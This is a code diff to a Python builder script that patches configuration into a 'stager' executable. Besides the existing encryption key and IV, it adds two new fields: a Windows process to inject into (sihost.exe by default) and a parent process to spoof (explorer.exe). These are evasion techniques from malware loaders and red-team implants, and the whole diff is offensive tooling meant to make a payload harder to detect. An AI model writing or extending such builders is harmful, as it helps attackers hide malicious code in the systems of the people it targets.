@@ -83,14 +83,18 @@ def patch_stager(cfg: dict) -> bool:
     if idx == -1:
         err("STAGERCFG magic not found in stager binary.")
         return False
-    key = cfg["key"].encode().ljust(32, b'\x00')[:32]
-    iv  = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
+    key           = cfg["key"].encode().ljust(32, b'\x00')[:32]
+    iv            = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
+    inject_target = cfg.get("stager_inject_target", r"C:\Windows\System32\sihost.exe").encode().ljust(64, b'\x00')[:64]
+    ppid_proc     = cfg.get("stager_ppid_proc",     "explorer.exe").encode().ljust(64, b'\x00')[:64]
     buf = bytearray(data)
     pos = idx + len(magic)
-    buf[pos:pos + 32] = key;  pos += 32
-    buf[pos:pos + 16] = iv
+    buf[pos:pos + 32] = key;           pos += 32
+    buf[pos:pos + 16] = iv;            pos += 16
+    buf[pos:pos + 64] = inject_target; pos += 64
+    buf[pos:pos + 64] = ppid_proc
     src.write_bytes(bytes(buf))
-    ok(f"Stager key/IV patched  ({src.stat().st_size // 1024} KB)")
+    ok(f"Stager patched  ({src.stat().st_size // 1024} KB)")
     stager_name = cfg.get("stager_filename", "").strip()
     if stager_name and stager_name != "stager_release.exe":
         dest = src.parent / stager_name
